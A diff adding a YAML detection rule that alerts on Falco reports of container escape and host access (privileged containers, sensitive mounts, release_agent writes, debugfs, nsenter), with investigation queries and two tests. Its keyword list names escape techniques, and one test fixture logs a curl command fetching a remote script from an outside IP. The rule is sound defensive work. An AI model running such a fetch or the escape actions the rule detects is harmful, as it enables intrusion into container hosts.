@@ -1,0 +1,66 @@
+id: cloudsec.falco.container-escape-or-host-access
+name: Falco saw container escape or host access behaviour
+description: >
+  A Falco rule about privileged containers, sensitive host mounts, namespace changes, release_agent
+  writes or debugfs fired. Each is a known route from inside a container to the node, and from the
+  node to every other workload on it.
+severity: critical
+status: active
+data_sources: ["falco:alerts"]
+query: |
+  _type=falco:alerts (rule:("privileged container" "container escape" "sensitive mount" "release agent" "release_agent" debugfs nsenter "change thread namespace" "mount launched in privileged" "container drift" "kernel module")
+   or tags=(T1611 mitre_privilege_escalation))
+window: 5m
+every: 1m
+group_by: [hostname, rule]
+dedup: 1h
+tags: [attack.privilege-escalation, attack.t1611]
+alert:
+  title: "Falco: {{ rule }} on {{ hostname }}"
+  fields:
+    - {label: "Rule", value: "{{ rule }}"}
+    - {label: "Priority", value: "{{ priority }}"}
+    - {label: "Host", value: "{{ hostname }}"}
+    - {label: "Output", value: "{{ output }}"}
+false_positives:
+  - "Node agents (CNI, CSI, monitoring) that run privileged by design; exclude their images."
+investigation:
+  - "Other Falco alerts on the host: _type=falco:alerts hostname=\"{{ hostname }}\" | stats count()
+    as alerts by rule, priority | sort -alerts"
+  - "Kubernetes API activity around the alert: _type=(k8s:audit aws:eksaudit) verb=(create patch
+    delete) objectRef.resource=(pods deployments daemonsets) | table _time, user.username, verb,
+    objectRef.namespace, objectRef.name, objectRef.subresource"
+  - "Pods created with elevated settings: _type=(k8s:audit aws:eksaudit) verb=create
+    objectRef.resource=pods (requestObject.**.securityContext.privileged=true or
+    requestObject.spec.hostPID=true) | table _time, user.username, objectRef.namespace,
+    objectRef.name"
+references:
+  - "https://falco.org/docs/reference/rules/default-rules/"
+  - "https://attack.mitre.org/techniques/T1611/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires on a privileged container rule"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "falco:alerts", "hostname": "worker-03",
+         "output": "Notice Launch Privileged Container", "priority": "Notice",
+         "rule": "Launch Privileged Container", "source": "syscall", "tags": ["container", "cis",
+         "mitre_privilege_escalation", "T1610"], "time": "2026-12-20T10:07:00Z",
+         "output_fields": {"k8s.ns.name": "default", "k8s.pod.name": "web-7d9c5b6f4-x2kqp",
+         "container.id": "ee97d9c4186f", "container.image.repository": "registry.example.com/web",
+         "user.name": "root"}}
+    expect: {alerts: 1}
+  - name: "quiet for an outbound connection rule"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "falco:alerts", "hostname": "worker-03",
+         "output": "11:40:02.118204551: Notice Unexpected outbound connection destination (command=curl -s http://203.0.113.80:8080/x.sh connection=10.0.1.25:51822->203.0.113.80:8080 user=www-data container_id=host)",
+         "priority": "Notice", "rule": "Unexpected outbound connection destination",
+         "source": "syscall", "tags": ["network", "mitre_command_and_control"],
+         "time": "2026-12-20T10:07:00Z", "output_fields": {"container.id": "host",
+         "evt.res": "ECONNREFUSED", "evt.time": 1797766802118204551, "fd.cip": "10.0.1.25",
+         "fd.cport": 51822, "fd.l4proto": "tcp", "fd.sip": "203.0.113.80", "fd.sport": 8080,
+         "proc.cmdline": "curl -s http://203.0.113.80:8080/x.sh", "user.name": "www-data",
+         "user.uid": 33}}
+    expect: {alerts: 0}
